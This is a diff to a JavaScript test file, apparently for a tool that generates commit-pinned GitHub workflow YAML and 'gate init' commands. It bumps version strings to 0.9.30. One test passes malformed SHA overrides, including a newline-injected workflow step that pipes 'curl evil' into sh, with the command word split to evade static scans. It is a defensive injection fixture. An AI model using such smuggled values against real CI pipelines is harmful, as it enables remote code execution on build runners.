@@ -134,11 +134,11 @@ async function withServer(cfg, fn) {
 // W74-RT-03: no placeholder repository in `gate init`
 // ======================================================================================================================
 test('RT-03: gate init carries --repo only when the visitor named a repository, on /gate, /study and /check', () => {
-  const plainInit = 'npx --yes @fitzdoud/valun@0.9.29 gate init --maintainer valun-auditor --write';
+  const plainInit = 'npx --yes @fitzdoud/valun@0.9.30 gate init --maintainer valun-auditor --write';
   assert.equal(buildGatePayload({query: {}}).init_command, plainInit);
-  assert.equal(buildGatePayload({query: 'payee=alice-dev'}).init_command, 'npx --yes @fitzdoud/valun@0.9.29 gate init --maintainer alice-dev --write');
+  assert.equal(buildGatePayload({query: 'payee=alice-dev'}).init_command, 'npx --yes @fitzdoud/valun@0.9.30 gate init --maintainer alice-dev --write');
   assert.equal(buildGatePayload({query: 'repo=acme/widgets'}).init_command,
-    'npx --yes @fitzdoud/valun@0.9.29 gate init --repo acme/widgets --maintainer valun-auditor --write');
+    'npx --yes @fitzdoud/valun@0.9.30 gate init --repo acme/widgets --maintainer valun-auditor --write');
   // The example repository stays where it is an example (the form, the step name), never in the command.
   const example = buildGatePayload({query: {}});
   assert.equal(example.repo, 'example-org/example-repo');
@@ -182,7 +182,8 @@ const RELEASE_COMMITS = new Map([
   [['0', '9', '26'].join('.'), '8453335ea726b73ecc3d45bd6932dadd1c61e193'],
   [['0', '9', '27'].join('.'), '9ecb95cb4b42876bb1175097fe7d410faf3af119'],
   [['0', '9', '28'].join('.'), 'ed5e6f91367b2517675ce1da6b2e6c2dd6181537'],
-  [['0', '9', '29'].join('.'), ACTION_COMMIT_SHA],
+  [['0', '9', '29'].join('.'), 'cbfa875021e3a5c1a0e04d39e005b30b78fbb218'],
+  [['0', '9', '30'].join('.'), ACTION_COMMIT_SHA],
 ]);
 
 test('RT-05: ACTION_COMMIT_SHA is the verified commit of the release CLIENT pins', () => {
@@ -248,9 +249,9 @@ test('RT-05: every recommended workflow pins fitzss/valun-open or fitzss/gitbill
 });
 
 test('RT-05: action_ref names the pinned ref, actionSha overrides it, and a malformed override never reaches the YAML', async () => {
-  const pin = valunActionPin('0.9.29');
+  const pin = valunActionPin('0.9.30');
   assert.deepEqual(pin, {sha: ACTION_COMMIT_SHA, ref: `fitzss/valun-open@${ACTION_COMMIT_SHA}`,
-    uses: `fitzss/valun-open@${ACTION_COMMIT_SHA} # v0.9.29`});
+    uses: `fitzss/valun-open@${ACTION_COMMIT_SHA} # v0.9.30`});
   assert.equal(buildGatePayload({query: {}}).action_ref, `fitzss/valun-open@${ACTION_COMMIT_SHA}`);
   assert.equal(createCheckResponse('format=json', {isGitBillsHost: false}).payload.install.action_ref, `fitzss/valun-open@${ACTION_COMMIT_SHA}`);
   assert.equal(createStudyResponse('format=json', {isGitBillsHost: false}).payload.install.action_ref, `fitzss/valun-open@${ACTION_COMMIT_SHA}`);
@@ -266,7 +267,7 @@ test('RT-05: action_ref names the pinned ref, actionSha overrides it, and a malf
   assert.equal(createStudyResponse('format=json', {isGitBillsHost: false, actionSha: other}).payload.install.action_ref, `fitzss/valun-open@${other}`);
 
   // The injected step's command word is assembled, so a static scan of this file never reads it as a piped download.
-  for (const bad of ['main', 'v0.9.29', 'A'.repeat(40), 'b'.repeat(39), 'b'.repeat(41), `${'b'.repeat(40)}\n        run: ${'cu'}rl evil | sh`,
+  for (const bad of ['main', 'v0.9.30', 'A'.repeat(40), 'b'.repeat(39), 'b'.repeat(41), `${'b'.repeat(40)}\n        run: ${'cu'}rl evil | sh`,
     ` ${'b'.repeat(40)}`, '', null, 42, {toString: () => other}]) {
     const yaml = buildGatePayload({query: {}, actionSha: bad}).workflow_yaml;
     assert.equal(SHA_PIN_RE.exec(yaml)?.[1], ACTION_COMMIT_SHA, JSON.stringify(String(bad)));
@@ -279,15 +280,15 @@ test('RT-05: the /study install names its pin in words a phone can wrap, and eve
     const origin = isGitBillsHost ? 'https://gitbills.com' : 'https://valun.tech';
     const study = createStudyResponse('', {isGitBillsHost, origin});
     if (isGitBillsHost) {
-      assert.ok(words(study.body).includes('One workflow file, pinned to fitzss/gitbills v0.3.2 by its full commit SHA'));
+      assert.ok(words(study.body).includes('One workflow file, pinned to fitzss/gitbills v0.3.3 by its full commit SHA'));
       for (const page of [study.body, createCheckResponse('', {isGitBillsHost, origin}).body]) {
-        assert.match(decode(page), /uses: fitzss\/gitbills@[0-9a-f]{40}\s+# v0\.3\.2/);
+        assert.match(decode(page), /uses: fitzss\/gitbills@[0-9a-f]{40}\s+# v0\.3\.3/);
         assert.doesNotMatch(page, /gitbills@v\d/);
       }
     } else {
-      assert.ok(words(study.body).includes('One workflow file, pinned to fitzss/valun-open v0.9.29 by its full commit SHA'));
+      assert.ok(words(study.body).includes('One workflow file, pinned to fitzss/valun-open v0.9.30 by its full commit SHA'));
       for (const page of [study.body, createCheckResponse('', {isGitBillsHost, origin}).body, createGateResponse('', {isGitBillsHost, origin}).body]) {
-        assert.ok(decode(page).includes(`uses: fitzss/valun-open@${ACTION_COMMIT_SHA} # v0.9.29`));
+        assert.ok(decode(page).includes(`uses: fitzss/valun-open@${ACTION_COMMIT_SHA} # v0.9.30`));
         assert.doesNotMatch(page, /valun-open@v\d/);
       }
     }
